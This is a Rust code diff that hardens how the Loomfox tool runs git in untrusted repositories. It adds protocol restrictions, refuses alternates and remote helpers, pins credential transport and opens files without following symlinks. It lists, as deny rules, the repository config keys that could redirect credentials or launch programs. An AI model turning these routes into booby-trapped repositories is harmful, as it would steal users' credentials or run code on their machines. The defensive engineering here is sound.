@@ -138,7 +138,25 @@ pub enum Hooks {
 pub const NOT_A_REPO: &str = "This folder isn't a git repository Loomfox can use.";
 
 /// Settings that would let a repository's own config run a program, overridden on every call.
-const HARDENED: [&str; 12] = [
+/// Replace refs, grafts (`GIT_GRAFT_FILE`, set with them) and commit-graph files off too
+/// (each would have reads show other content or parents than the commits hold, and than what
+/// is pushed), and git's check of each file's stat data at its strictest.
+const HARDENED: [&str; 24] = [
+    "-c",
+    "core.useReplaceRefs=false",
+    // git:// runs `core.gitProxy`, which a repository's own config (read first) can name.
+    "-c",
+    "protocol.git.allow=never",
+    // Borrowed objects (`objects/info/alternates`) would run this to list their refs.
+    "-c",
+    "core.alternateRefsCommand=true",
+    // A commit-graph file (which anyone writing `.git` can forge) could say other parents.
+    "-c",
+    "core.commitGraph=false",
+    "-c",
+    "core.trustctime=true",
+    "-c",
+    "core.checkStat=default",
     "-c",
     "core.fsmonitor=false",
     "-c",
@@ -212,8 +230,28 @@ fn command_with(dir: Option<&Path>, args: &[&str], mut hooks: Hooks, given: Opti
         },
         None => Vec::new(),
     };
+    let untrusted = dir.is_some_and(|dir| sub != "init" && !trusted(dir));
+    let remote = REMOTE.contains(&sub);
+    let mut drivers = drivers;
+    if untrusted && !remote {
+        // A call that isn't meant to reach a remote reaches none, whatever the repository says.
+        drivers.extend(["-c", "protocol.allow=never", "-c", "protocol.file.allow=never"].map(String::from));
+    }
     let credentials = given.unwrap_or_else(|| credentials(dir, sub));
     let mut command = command_in(dir, args, hooks, &drivers, credentials);
+    if untrusted {
+        // Wins over every `protocol.*` key a repository's config sets (and a `remote.*.vcs`
+        // helper is a protocol of its own): https and ssh for a remote call, nothing otherwise.
+        #[allow(unused_mut)]
+        let mut allowed = if remote { "https:ssh".to_string() } else { "none".to_string() };
+        #[cfg(test)]
+        if remote && TEST_STAND_IN.with(|base| base.borrow().is_some()) {
+            allowed.push_str(":http:file");
+        } else if remote && TEST_FILE_REMOTES.with(std::cell::Cell::get) {
+            allowed.push_str(":file");
+        }
+        command.env("GIT_ALLOW_PROTOCOL", allowed);
+    }
     // The same as `--attr-source`, for anything git runs that reads attributes itself.
     if let Some(tree) = attr_tree {
         command.env("GIT_ATTR_SOURCE", tree);
@@ -272,6 +310,9 @@ fn parse_git_version(text: &str) -> Option<(u32, u32)> {
 /// includes other files, which can resolve differently (`includeIf "onbranch:…"`, `gitdir:`,
 /// `hasconfig:`) when the overrides are listed than when checkout, merge or commit run. Reads go
 /// on: they list drivers with includes followed, as they resolve at that moment.
+const PARTIAL_CLONE: &str =
+    "This repository is a partial clone, and this git could fetch from it while reading, so Loomfox won't run git here until you update git to 2.45 or trust it.";
+
 fn untrusted_overrides(
     dir: &Path,
     read: bool,
@@ -292,6 +333,16 @@ fn untrusted_overrides(
     if worktree_config {
         keys.extend(worktree_keys("--no-includes")?);
     }
+    // Git before 2.44.1 ignores GIT_NO_LAZY_FETCH (2.45 is the first minor version past it): reading an object a partial clone lacks would
+    // fetch it from the promisor remote, running that remote's transport.
+    let partial = |key: &String| {
+        let key = key.to_ascii_lowercase();
+        key == "extensions.partialclone"
+            || (key.starts_with("remote.") && (key.ends_with(".promisor") || key.ends_with(".partialclonefilter")))
+    };
+    if !version.is_some_and(|version| version >= (2, 45)) && keys.iter().any(partial) {
+        return Err(PARTIAL_CLONE.into());
+    }
     let includes = keys.iter().any(|key| {
         let section = key.split('.').next().unwrap_or_default();
         section.eq_ignore_ascii_case("include") || section.eq_ignore_ascii_case("includeIf")
@@ -303,6 +354,9 @@ fn untrusted_overrides(
         keys = scoped_keys(&config_listing(dir, &["--includes", "--list", "--show-scope"])?)?;
         if worktree_config {
             keys.extend(worktree_keys("--includes")?);
+        }
+        if !version.is_some_and(|version| version >= (2, 45)) && keys.iter().any(partial) {
+            return Err(PARTIAL_CLONE.into());
         }
     }
     let sha256 = listing.split('\0').any(|entry| {
@@ -381,6 +435,8 @@ thread_local! {
     /// A test's local stand-in for github.com (a server's or a folder's URL, ending in `/`),
     /// for the calls that carry the user's helpers.
     static TEST_STAND_IN: std::cell::RefCell<Option<String>> = const { std::cell::RefCell::new(None) };
+    /// A test pushing from a repository that isn't trusted to a bare repository on disk.
+    pub(crate) static TEST_FILE_REMOTES: std::cell::Cell<bool> = const { std::cell::Cell::new(false) };
 }
 
 /// Subcommands that reach a remote, so may need the user's credentials (HTTPS).
@@ -405,7 +461,14 @@ pub const REDIRECTS_CREDENTIALS: &str = "This repository's own git settings chan
 /// Pinned whenever the user's credential helpers are passed to a repository that isn't
 /// trusted: credentials go over verified TLS, with nothing added; the proxy and CA certificates
 /// are pinned to the user's own ([`UserRemote`]).
-const PIN_TRANSPORT: [&str; 10] = [
+const PIN_TRANSPORT: [&str; 16] = [
+    // Only https and ssh: no `name::url` remote helper the repository's config could allow.
+    "-c",
+    "protocol.allow=never",
+    "-c",
+    "protocol.https.allow=always",
+    "-c",
+    "protocol.ssh.allow=always",
     "-c",
     "protocol.http.allow=never",
     "-c",
@@ -434,9 +497,9 @@ pub fn keeps_credentials_where_they_go(dir: &Path) -> bool {
     entries.iter().all(|entry| {
         let (key, value) = entry.split_once('\n').unwrap_or((entry, ""));
         let key = key.to_ascii_lowercase();
-        let redirects = ["url.", "http.", "credential.", "include.", "includeif."].iter().any(|prefix| key.starts_with(prefix))
+        let redirects = ["url.", "http.", "credential.", "include.", "includeif.", "protocol."].iter().any(|prefix| key.starts_with(prefix))
             || (key.starts_with("remote.")
-                && (key.ends_with(".pushurl") || key.ends_with(".proxy") || key.ends_with(".proxyauthmethod")
+                && (key.ends_with(".pushurl") || key.ends_with(".proxy") || key.ends_with(".proxyauthmethod") || key.ends_with(".vcs")
                     || (key.ends_with(".url") && crate::pr::github_repo(value).is_none())));
         !redirects
     })
@@ -588,6 +651,10 @@ fn command_in(dir: Option<&Path>, args: &[&str], hooks: Hooks, drivers: &[String
     command
         .env("GIT_TERMINAL_PROMPT", "0")
         .env("GIT_OPTIONAL_LOCKS", "0")
+        .env("GIT_NO_REPLACE_OBJECTS", "1")
+        // A missing object never fetches from a promisor remote (which runs its transport).
+        .env("GIT_NO_LAZY_FETCH", "1")
+        .env("GIT_GRAFT_FILE", if cfg!(windows) { "NUL" } else { "/dev/null" })
         .stdin(std::process::Stdio::null());
     command
 }
@@ -1017,7 +1084,7 @@ pub fn push_branch(dir: &Path, branch: &str) -> Result<(), String> {
         ));
     }
     let refspec = format!("refs/heads/{branch}:refs/heads/{branch}");
-    if !push_refspec(dir, &refspec, true)? {
+    if !push_refspec(dir, &refspec, true, None)? {
         return Ok(());
     }
     // Pushed to the URL, not the remote: the branch tracks origin's copy as `push -u` would.
@@ -1030,24 +1097,37 @@ pub fn push_branch(dir: &Path, branch: &str) -> Result<(), String> {
 
 /// Pushes exactly `commit` (a full id) to origin's `branch`, whatever `branch` points at here
 /// now, as [`push_branch`] reaches origin. Origin's copy here then reads `commit`.
-pub fn push_commit(dir: &Path, commit: &str, branch: &str) -> Result<(), String> {
+/// With `lease` (a full id): only while origin's `branch` is exactly that commit
+/// (`--force-with-lease`), whatever this repository's copy of origin says.
+pub fn push_commit(dir: &Path, commit: &str, branch: &str, lease: Option<&str>) -> Result<(), String> {
     check_plain_branch(dir, branch)?;
-    if commit.len() < 40 || !commit.chars().all(|c| c.is_ascii_hexdigit()) {
+    let full = |id: &str| id.len() >= 40 && id.chars().all(|c| c.is_ascii_hexdigit());
+    if !full(commit) {
         return Err(format!("{commit} isn't a full commit id."));
     }
-    push_refspec(dir, &format!("{commit}:refs/heads/{branch}"), false)?;
+    let lease = match lease {
+        Some(id) if !full(id) => return Err(format!("{id} isn't a full commit id.")),
+        Some(id) => Some(format!("--force-with-lease=refs/heads/{branch}:{id}")),
+        None => None,
+    };
+    push_refspec(dir, &format!("{commit}:refs/heads/{branch}"), false, lease.as_deref())?;
     git(dir, &["update-ref", &format!("refs/remotes/origin/{branch}"), commit])?;
     Ok(())
 }
 
 /// `git push origin <refspec>` as [`push_branch`] does it (`upstream`: with `-u`). Ok(true) when
 /// it went to origin's URL directly, so tracking is the caller's to set.
-fn push_refspec(dir: &Path, refspec: &str, upstream: bool) -> Result<bool, String> {
+fn push_refspec(dir: &Path, refspec: &str, upstream: bool, lease: Option<&str>) -> Result<bool, String> {
+    refuse_alternates(dir)?;
+    // Origin's own git-receive-pack, never a program the repository's config names.
+    let mut fixed = vec!["--receive-pack=git-receive-pack"];
+    fixed.extend(lease);
     let by_name = |extra: &[&str]| {
         let mut args = vec!["push"];
         if upstream {
             args.push("-u");
         }
+        args.extend_from_slice(&fixed);
         args.extend_from_slice(extra);
         args.extend_from_slice(&["--end-of-options", "origin", refspec]);
         git_user(dir, &args).map(|_| ())
@@ -1060,7 +1140,10 @@ fn push_refspec(dir: &Path, refspec: &str, upstream: bool) -> Result<bool, Strin
         return by_name(&[]).map(|_| false).map_err(|error| format!("{error}\n{REDIRECTS_CREDENTIALS}"));
     };
     let helpers = Credentials::User(user_remote());
-    let output = command_with(Some(dir), &["push", "--end-of-options", &url, refspec], Hooks::User, Some(helpers))?
+    let mut args = vec!["push"];
+    args.extend_from_slice(&fixed);
+    args.extend_from_slice(&["--end-of-options", &url, refspec]);
+    let output = command_with(Some(dir), &args, Hooks::User, Some(helpers))?
         .output()
         .map_err(|error| format!("could not run git: {error}"))?;
     if !output.status.success() {
@@ -1068,6 +1151,34 @@ fn push_refspec(dir: &Path, refspec: &str, upstream: bool) -> Result<bool, Strin
         return Err(if stderr.is_empty() { "git push failed".into() } else { stderr });
     }
     Ok(true)
+}
+
+/// Refuses, in a repository that isn't trusted, when its config picks a remote helper or
+/// transport, or when it borrows objects from elsewhere
+/// (`objects/info/alternates`, `http-alternates`): with them a fetch or push runs
+/// `core.alternateRefsCommand`, a program its config can name.
+fn refuse_alternates(dir: &Path) -> Result<(), String> {
+    if trusted(dir) {
+        return Ok(());
+    }
+    // A remote helper (`remote.*.vcs`) or a transport its config allows: refused outright, on
+    // top of GIT_ALLOW_PROTOCOL, which already wins over them.
+    let (_, keys, _) = git_output(dir, &["config", "--show-scope", "--name-only", "--get-regexp", r"^(protocol\..*|remote\..*\.vcs)$"])?;
+    // Loomfox's own `-c` settings show as the command scope.
+    let found = keys.lines().filter_map(|line| line.split_once('\t')).find(|(scope, _)| *scope != "command");
+    if let Some((_, key)) = found {
+        return Err(format!("This repository's settings choose how git reaches its remote ({key}), so Loomfox won't fetch or push here until you trust it."));
+    }
+    let common = git(dir, &["rev-parse", "--git-common-dir"])?;
+    let info = dir.join(common.trim()).join("objects/info");
+    for name in ["alternates", "http-alternates"] {
+        if std::fs::symlink_metadata(info.join(name)).is_ok_and(|meta| meta.len() > 0 || !meta.is_file()) {
+            return Err(format!(
+                "This repository borrows objects from elsewhere ({name}), so Loomfox won't fetch or push here until you trust it."
+            ));
+        }
+    }
+    Ok(())
 }
 
 /// For a repository that isn't trusted, where origin is on github.com and nothing of its own
@@ -1115,7 +1226,15 @@ fn github_url(url: &str) -> Option<String> {
 /// overrides [`command`] adds there, with `GIT_ATTR_SOURCE` at the empty tree.
 pub fn hardened_env(repo: Option<&Path>) -> Vec<(String, String)> {
     let mut args: Vec<String> = HARDENED.iter().chain(NOT_CLONE.iter()).chain(NO_HELPER.iter()).chain(BACKGROUND.iter()).map(|arg| arg.to_string()).collect();
-    let mut env = vec![("GIT_CONFIG_NOSYSTEM".to_string(), "1".to_string())];
+    let mut env: Vec<(String, String)> = [
+        ("GIT_CONFIG_NOSYSTEM", "1"),
+        ("GIT_NO_LAZY_FETCH", "1"),
+        ("GIT_NO_REPLACE_OBJECTS", "1"),
+        ("GIT_GRAFT_FILE", if cfg!(windows) { "NUL" } else { "/dev/null" }),
+    ]
+    .into_iter()
+    .map(|(key, value)| (key.to_string(), value.to_string()))
+    .collect();
     if let Some(repo) = repo.filter(|repo| locate(repo).is_some() && !trusted(repo))
         && let Ok((overrides, tree)) = untrusted_overrides(repo, true, git_version())
     {
@@ -1175,22 +1294,163 @@ pub fn tree_of(dir: &Path, rev: &str) -> Result<String, String> {
 /// How long one git call of [`work_tree_id`] may run before it is killed.
 const WORK_TREE_TIMEOUT: std::time::Duration = std::time::Duration::from_secs(120);
 
-/// `path` opened to read, refusing a symlink in its place (it may have been swapped in since
-/// it was looked at).
-fn open_no_follow(path: &Path) -> Result<std::fs::File, String> {
-    let mut options = std::fs::OpenOptions::new();
-    options.read(true);
-    #[cfg(unix)]
-    {
-        use std::os::unix::fs::OpenOptionsExt;
-        options.custom_flags(libc::O_NOFOLLOW);
+/// What a working-tree path is, looked up inside the worktree without following any link.
+enum Beneath {
+    /// Not there, or behind a link or a file in place of one of its folders: git reads that
+    /// path as deleted too.
+    Missing,
+    Dir,
+    /// A link, with its target's bytes.
+    Link(Vec<u8>),
+    /// A file, opened to read, and whether it is executable (from the opened file itself).
+    File(std::fs::File, bool),
+}
+
+/// `rel` (a path git listed, `/`-separated) under `root`, each folder on the way opened without
+/// following a link (`O_NOFOLLOW`, one part at a time from `root`), so a folder swapped for a
+/// link to somewhere outside the worktree is never read through, before or while it is read.
+/// The file's kind and mode come from what was opened, not from a second look at the name.
+#[cfg(unix)]
+fn beneath(root: &Path, rel: &str) -> Result<Beneath, String> {
+    use std::ffi::CString;
+    use std::os::fd::{AsRawFd, FromRawFd, OwnedFd};
+    use std::os::unix::ffi::OsStrExt;
+    let shown = || root.join(rel).display().to_string();
+    let fail = |error: std::io::Error| format!("{}: {error}", shown());
+    let name = |part: &str| CString::new(part).map_err(|_| format!("{}: a name with a NUL byte", shown()));
+    // The worktree itself is where it is (its own path may pass through links, as /tmp does).
+    let root = CString::new(root.as_os_str().as_bytes()).map_err(|_| format!("{}: a name with a NUL byte", root.display()))?;
+    // SAFETY: a NUL-terminated path; the descriptor returned is checked, then owned.
+    let fd = unsafe { libc::open(root.as_ptr(), libc::O_RDONLY | libc::O_DIRECTORY | libc::O_CLOEXEC) };
+    if fd < 0 {
+        return Err(fail(std::io::Error::last_os_error()));
     }
-    let file = options.open(path).map_err(|error| format!("{}: {error}", path.display()))?;
-    let meta = file.metadata().map_err(|error| format!("{}: {error}", path.display()))?;
+    // SAFETY: `fd` was just opened and nothing else owns it.
+    let mut folder = unsafe { OwnedFd::from_raw_fd(fd) };
+    let parts: Vec<&str> = rel.trim_end_matches('/').split('/').filter(|part| !part.is_empty()).collect();
+    let Some((last, folders)) = parts.split_last() else { return Ok(Beneath::Dir) };
+    if parts.iter().any(|part| *part == "." || *part == "..") {
+        return Err(format!("{}: not a plain path", shown()));
+    }
+    for part in folders {
+        let part = name(part)?;
+        // SAFETY: a valid descriptor and a NUL-terminated name; the result is checked, then owned.
+        let fd = unsafe {
+            libc::openat(folder.as_raw_fd(), part.as_ptr(), libc::O_RDONLY | libc::O_DIRECTORY | libc::O_NOFOLLOW | libc::O_CLOEXEC)
+        };
+        if fd < 0 {
+            let error = std::io::Error::last_os_error();
+            return match error.raw_os_error() {
+                // Gone, a link (ELOOP) or not a folder (ENOTDIR): its files aren't there.
+                Some(libc::ENOENT | libc::ELOOP | libc::ENOTDIR) => Ok(Beneath::Missing),
+                _ => Err(fail(error)),
+            };
+        }
+        // SAFETY: as above.
+        folder = unsafe { OwnedFd::from_raw_fd(fd) };
+    }
+    let last = name(last)?;
+    // SAFETY: an all-zero `stat` is a valid value for fstatat to fill in.
+    let mut stat: libc::stat = unsafe { std::mem::zeroed() };
+    // SAFETY: a valid descriptor, a NUL-terminated name and a `stat` to write.
+    if unsafe { libc::fstatat(folder.as_raw_fd(), last.as_ptr(), &mut stat, libc::AT_SYMLINK_NOFOLLOW) } != 0 {
+        let error = std::io::Error::last_os_error();
+        return match error.raw_os_error() {
+            Some(libc::ENOENT | libc::ENOTDIR) => Ok(Beneath::Missing),
+            _ => Err(fail(error)),
+        };
+    }
+    match stat.st_mode & libc::S_IFMT {
+        libc::S_IFDIR => Ok(Beneath::Dir),
+        libc::S_IFLNK => {
+            let mut target = vec![0u8; 4096];
+            loop {
+                // SAFETY: a valid descriptor and name, and a buffer of `target.len()` bytes.
+                let read = unsafe { libc::readlinkat(folder.as_raw_fd(), last.as_ptr(), target.as_mut_ptr().cast(), target.len()) };
+                if read < 0 {
+                    return Err(fail(std::io::Error::last_os_error()));
+                }
+                let read = read as usize;
+                if read < target.len() {
+                    target.truncate(read);
+                    return Ok(Beneath::Link(target));
+                }
+                target.resize(target.len() * 2, 0);
+            }
+        },
+        libc::S_IFREG => {
+            // SAFETY: a valid descriptor and a NUL-terminated name; the result is checked, then owned.
+            let fd = unsafe {
+                libc::openat(folder.as_raw_fd(), last.as_ptr(), libc::O_RDONLY | libc::O_NOFOLLOW | libc::O_NONBLOCK | libc::O_CLOEXEC)
+            };
+            if fd < 0 {
+                return Err(fail(std::io::Error::last_os_error()));
+            }
+            // SAFETY: as above.
+            let file = std::fs::File::from(unsafe { OwnedFd::from_raw_fd(fd) });
+            // Looked at again through what was opened: swapped since, it is refused.
+            let meta = file.metadata().map_err(fail)?;
+            if !meta.is_file() {
+                return Err(format!("{} isn't a file.", shown()));
+            }
+            Ok(Beneath::File(file, crate::platform::runnable(&meta)))
+        },
+        _ => Err(format!("{} isn't a file, folder or link.", shown())),
+    }
+}
+
+/// [`beneath`] where there is no `openat`: each folder on the way is looked at without
+/// following it, and the file is checked again once it is open.
+#[cfg(not(unix))]
+fn beneath(root: &Path, rel: &str) -> Result<Beneath, String> {
+    let shown = || root.join(rel).display().to_string();
+    let fail = |error: std::io::Error| format!("{}: {error}", shown());
+    let parts: Vec<&str> = rel.trim_end_matches('/').split('/').filter(|part| !part.is_empty()).collect();
+    let Some((last, folders)) = parts.split_last() else { return Ok(Beneath::Dir) };
+    if parts.iter().any(|part| *part == "." || *part == "..") {
+        return Err(format!("{}: not a plain path", shown()));
+    }
+    let mut at = root.to_path_buf();
+    for part in folders {
+        at.push(part);
+        match std::fs::symlink_metadata(&at) {
+            Ok(meta) if meta.is_dir() && !meta.file_type().is_symlink() => {},
+            Ok(_) => return Ok(Beneath::Missing),
+            Err(error) if error.kind() == std::io::ErrorKind::NotFound => return Ok(Beneath::Missing),
+            Err(error) => return Err(fail(error)),
+        }
+    }
+    at.push(last);
+    let meta = match std::fs::symlink_metadata(&at) {
+        Ok(meta) => meta,
+        Err(error) if error.kind() == std::io::ErrorKind::NotFound => return Ok(Beneath::Missing),
+        Err(error) => return Err(fail(error)),
+    };
+    if meta.file_type().is_symlink() {
+        let target = std::fs::read_link(&at).map_err(fail)?;
+        return Ok(Beneath::Link(target.as_os_str().as_encoded_bytes().to_vec()));
+    }
+    if meta.is_dir() {
+        return Ok(Beneath::Dir);
+    }
     if !meta.is_file() {
-        return Err(format!("{} isn't a file.", path.display()));
+        return Err(format!("{} isn't a file, folder or link.", shown()));
     }
-    Ok(file)
+    let file = std::fs::File::open(&at).map_err(fail)?;
+    let opened = file.metadata().map_err(fail)?;
+    // Each folder on the way, again: one swapped for a link while it opened is refused.
+    let mut again = root.to_path_buf();
+    for part in folders {
+        again.push(part);
+        if !std::fs::symlink_metadata(&again).is_ok_and(|meta| meta.is_dir() && !meta.file_type().is_symlink()) {
+            return Err(format!("{} moved while it was read.", shown()));
+        }
+    }
+    if !opened.is_file() || !std::fs::symlink_metadata(&at).is_ok_and(|meta| meta.is_file()) {
+        return Err(format!("{} isn't a file.", shown()));
+    }
+    let exec = crate::platform::runnable(&opened);
+    Ok(Beneath::File(file, exec))
 }
 
 /// The id of the tree `dir`'s working tree would commit as now: its tracked files as they are
@@ -1205,9 +1465,18 @@ pub fn work_tree_id(dir: &Path) -> Result<String, String> {
     let scratch = tempfile::Builder::new().prefix("loomfox-index").tempdir().map_err(|error| format!("no scratch folder: {error}"))?;
     let copy = scratch.path().join("index");
     // A copy keeps git's record of each file's size and time, so status reads only changed
-    // files again (and any whose record it can't trust).
+    // files again (and any whose record it can't trust). It keeps the index's own time too, which
+    // tells git which records it can't trust (a file changed in the second the index was
+    // written): Linux's copy gives the copy a new time, and status would then take such a file
+    // from its record where `git add` reads it again.
     if Path::new(&index).is_file() {
         std::fs::copy(&index, &copy).map_err(|error| format!("{index}: {error}"))?;
+        let written = std::fs::metadata(&index).and_then(|meta| meta.modified()).map_err(|error| format!("{index}: {error}"))?;
+        std::fs::File::options()
+            .write(true)
+            .open(&copy)
+            .and_then(|file| file.set_modified(written))
+            .map_err(|error| format!("{index}: {error}"))?;
     }
     // Every call reads its input from a file and writes to files, so no pipe can fill up and
     // stall it, and one that runs too long is killed.
@@ -1251,10 +1520,18 @@ pub fn work_tree_id(dir: &Path) -> Result<String, String> {
             Err(if stderr.is_empty() { format!("git {} failed", args.join(" ")) } else { stderr })
         }
     };
-    // A file's bytes, as git would store them with no filter: the file itself is git's input
-    // (opened here, never following a link), so no name is passed to git to misread.
-    let hash = |file: std::fs::File| -> Result<String, String> {
-        let sha = call(&["hash-object", "-w", "--no-filters", "--stdin"], Some(file))?.trim().to_string();
+    // A file's bytes, as `git add` would store them: the file itself is git's input (opened
+    // here, never following a link). A file's `path` gives git its attributes, so line endings
+    // are converted as core.autocrlf and `text`/`eol` say (a CRLF file reviewed on Windows is
+    // committed with LF); the repository's filter programs never run here ([`Hooks::Off`]). A
+    // link's target is stored as it is.
+    let hash = |file: std::fs::File, path: Option<&str>| -> Result<String, String> {
+        let as_path = path.map(|path| format!("--path={path}"));
+        let args = match &as_path {
+            Some(as_path) => vec!["hash-object", "-w", as_path.as_str(), "--stdin"],
+            None => vec!["hash-object", "-w", "--no-filters", "--stdin"],
+        };
+        let sha = call(&args, Some(file))?.trim().to_string();
         if sha.is_empty() { Err("git hash-object gave no id".into()) } else { Ok(sha) }
     };
     let zeros = |sha_len: usize| "0".repeat(sha_len);
@@ -1289,38 +1566,33 @@ pub fn work_tree_id(dir: &Path) -> Result<String, String> {
         if gitlinks.contains(path.trim_end_matches('/')) {
             continue;
         }
-        let at = dir.join(path);
-        let meta = match std::fs::symlink_metadata(&at) {
-            Ok(meta) => meta,
-            Err(error) if error.kind() == std::io::ErrorKind::NotFound => {
-                lines.push(format!("0 {}\t{path}", zeros(sha_len)));
-                continue;
+        match beneath(dir, path)? {
+            Beneath::Missing => lines.push(format!("0 {}\t{path}", zeros(sha_len))),
+            Beneath::Dir => {
+                // A repository of its own, not yet added: at its HEAD, as `git add` would take it.
+                let path = path.trim_end_matches('/');
+                let head = head(&dir.join(path)).ok_or_else(|| format!("Couldn't read the HEAD of the repository in {path}."))?;
+                lines.push(format!("160000 {head}\t{path}"));
             },
-            Err(error) => return Err(format!("{}: {error}", at.display())),
-        };
-        if meta.is_dir() {
-            // A repository of its own, not yet added: at its HEAD, as `git add` would take it.
-            let path = path.trim_end_matches('/');
-            let head = head(&dir.join(path)).ok_or_else(|| format!("Couldn't read the HEAD of the repository in {path}."))?;
-            lines.push(format!("160000 {head}\t{path}"));
-        } else if meta.file_type().is_symlink() {
-            let target = std::fs::read_link(&at).map_err(|error| format!("{}: {error}", at.display()))?;
-            let mut held = tempfile::tempfile().map_err(|error| format!("no scratch file: {error}"))?;
-            {
-                use std::io::{Seek, Write};
-                held.write_all(target.as_os_str().as_encoded_bytes()).map_err(|error| error.to_string())?;
-                held.seek(std::io::SeekFrom::Start(0)).map_err(|error| error.to_string())?;
-            }
-            lines.push(format!("120000 {}\t{path}", hash(held)?));
-        } else if meta.is_file() {
-            let mode = match modes.get(path).map(String::as_str) {
-                _ if file_mode => if crate::platform::is_executable(&at) { "100755" } else { "100644" },
-                Some("100755") => "100755",
-                _ => "100644",
-            };
-            lines.push(format!("{mode} {}\t{path}", hash(open_no_follow(&at)?)?));
-        } else {
-            return Err(format!("{} isn't a file, folder or link.", at.display()));
+            Beneath::Link(target) => {
+                let mut held = tempfile::tempfile().map_err(|error| format!("no scratch file: {error}"))?;
+                {
+                    use std::io::{Seek, Write};
+                    held.write_all(&target).map_err(|error| error.to_string())?;
+                    held.seek(std::io::SeekFrom::Start(0)).map_err(|error| error.to_string())?;
+                }
+                lines.push(format!("120000 {}\t{path}", hash(held, None)?));
+            },
+            Beneath::File(file, exec) => {
+                // As `git add` takes it: the exec bit from disk where git trusts it
+                // (`core.fileMode`), else the mode the index records.
+                let mode = match modes.get(path).map(String::as_str) {
+                    _ if file_mode => if exec { "100755" } else { "100644" },
+                    Some("100755") => "100755",
+                    _ => "100644",
+                };
+                lines.push(format!("{mode} {}\t{path}", hash(file, Some(path))?));
+            },
         }
     }
     if !lines.is_empty() {
@@ -1641,14 +1913,20 @@ pub fn fetch_branch(repo: &Path, branch: &str, timeout: std::time::Duration) -> 
     let refspec = format!("+refs/heads/{branch}:refs/remotes/origin/{branch}");
     // Not trusted: the user's helpers only for a github.com URL literal, else none by name.
     let destination = (!trusted(repo)).then(|| github_destination(repo)).flatten();
+    refuse_alternates(repo)?;
+    // Origin's own git-upload-pack, never a program the repository's config names.
     let mut command = match &destination {
         Some(url) => command_with(
             Some(repo),
-            &["fetch", "--quiet", "--no-tags", "--end-of-options", url, &refspec],
+            &["fetch", "--quiet", "--no-tags", "--upload-pack=git-upload-pack", "--end-of-options", url, &refspec],
             Hooks::Off,
             Some(Credentials::User(user_remote())),
         )?,
-        None => command(Some(repo), &["fetch", "--quiet", "--no-tags", "--end-of-options", "origin", &refspec], Hooks::Off)?,
+        None => command(
+            Some(repo),
+            &["fetch", "--quiet", "--no-tags", "--upload-pack=git-upload-pack", "--end-of-options", "origin", &refspec],
+            Hooks::Off,
+        )?,
     };
     command.stdin(Stdio::null()).stdout(Stdio::null()).stderr(Stdio::piped());
     crate::platform::own_group(&mut command);
@@ -1843,23 +2121,37 @@ pub fn merge_commit_into(repo: &Path, base: &str, base_sha: &str, branch_sha: &s
     if commit_of(repo, &base_ref).as_deref() != Some(base_sha) {
         return Err(moved());
     }
-    let (base_sha, branch_sha) = (base_sha.to_string(), branch_sha.to_string());
-    let (ok, out, err) = git_output(repo, &["merge-tree", "--write-tree", "--name-only", &base_sha, &branch_sha])
-        .map_err(MergeError::Git)?;
-    let mut lines = out.lines();
-    let tree = lines.next().unwrap_or_default().trim().to_string();
-    if !ok {
-        if tree.is_empty() {
-            return Err(MergeError::Git(err));
-        }
-        let mut files: Vec<String> = lines.take_while(|line| !line.is_empty()).map(str::to_string).collect();
-        files.dedup();
-        return Err(MergeError::Conflicts(files));
+    let tree = match merge_tree(repo, base_sha, branch_sha).map_err(MergeError::Git)? {
+        Ok(tree) => tree,
+        Err(files) => return Err(MergeError::Conflicts(files)),
+    };
+    commit_tree_into(repo, base, base_sha, branch_sha, &tree, message)
+}
+
+/// A commit of `tree` on `parent`, written to the object store only (no ref moves): how
+/// uncommitted work would commit, so its merge can be worked out before it is made.
+pub fn commit_of_tree(repo: &Path, tree: &str, parent: &str) -> Result<String, String> {
+    Ok(commit(repo, &["commit-tree", tree, "-p", parent, "-m", "Uncommitted work"])?.trim().to_string())
+}
+
+/// The merge commit of `base_sha` and `branch_sha` with exactly `tree` (already checked: the
+/// merge is never redone here), moved onto `base` as [`merge_commit_into`] does: only from
+/// `base_sha`, else nothing moves. Refuses, before moving anything, when the commit made
+/// doesn't hold `tree`.
+pub fn commit_tree_into(repo: &Path, base: &str, base_sha: &str, branch_sha: &str, tree: &str, message: &str) -> Result<String, MergeError> {
+    let base_ref = format!("refs/heads/{base}");
+    let moved = || MergeError::Moved(format!("{base} moved while merging, so nothing was merged."));
+    if commit_of(repo, &base_ref).as_deref() != Some(base_sha) {
+        return Err(moved());
     }
-    let commit_sha = commit(repo, &["commit-tree", &tree, "-p", &base_sha, "-p", &branch_sha, "-m", message])
+    let (base_sha, branch_sha) = (base_sha.to_string(), branch_sha.to_string());
+    let commit_sha = commit(repo, &["commit-tree", tree, "-p", &base_sha, "-p", &branch_sha, "-m", message])
         .map_err(MergeError::Git)?
         .trim()
         .to_string();
+    if tree_of(repo, &commit_sha).ok().as_deref() != Some(tree) {
+        return Err(MergeError::Git(format!("The merge commit doesn't hold the merge that was checked, so {base} didn't move.")));
+    }
     let checkout = list_worktrees(repo)
         .map_err(MergeError::Git)?
         .into_iter()
@@ -1969,11 +2261,18 @@ pub fn move_worktree(repo: &Path, from: &Path, to: &Path) -> Result<(), String> 
 
 
 /// One file's changes.
-#[derive(Clone, Debug, PartialEq, Eq)]
+#[derive(Clone, Debug, Default, PartialEq, Eq)]
 pub struct FileDiff {
     pub path: String,
     /// Unified diff text, starting at its `diff --git` line.
     pub text: String,
+    /// From a tree walk ([`diff_trees`]): each side's mode as the tree holds it (`100644`,
+    /// `100755`, `120000`), none for a side that isn't there. Never read from `text`; a diff
+    /// read as git text leaves both empty.
+    pub old_mode: Option<String>,
+    pub new_mode: Option<String>,
+    /// For a new side that is a symlink: where it points, its blob's bytes as UTF-8.
+    pub link_target: Option<String>,
 }
 
 /// What the folder `dir` changed since it left `base`: committed and uncommitted changes to
@@ -1986,13 +2285,322 @@ pub fn diff_from(dir: &Path, base: &str) -> Result<Vec<FileDiff>, String> {
         let (_, out, _) = git_output(dir, &["diff", "--no-color", "--no-index", "--", "/dev/null", file])?;
         text.push_str(&out);
     }
+    Ok(split_diff(&text))
+}
+
+/// `git diff` text, one entry per file.
+fn split_diff(text: &str) -> Vec<FileDiff> {
     let mut files: Vec<FileDiff> = Vec::new();
     for chunk in text.split("diff --git ").filter(|chunk| !chunk.trim().is_empty()) {
         let header = chunk.lines().next().unwrap_or_default();
         let path = header.rsplit_once(" b/").map(|(_, path)| path).unwrap_or(header).to_string();
-        files.push(FileDiff { path, text: format!("diff --git {chunk}") });
+        files.push(FileDiff { path, text: format!("diff --git {chunk}"), ..FileDiff::default() });
     }
-    Ok(files)
+    files
+}
+
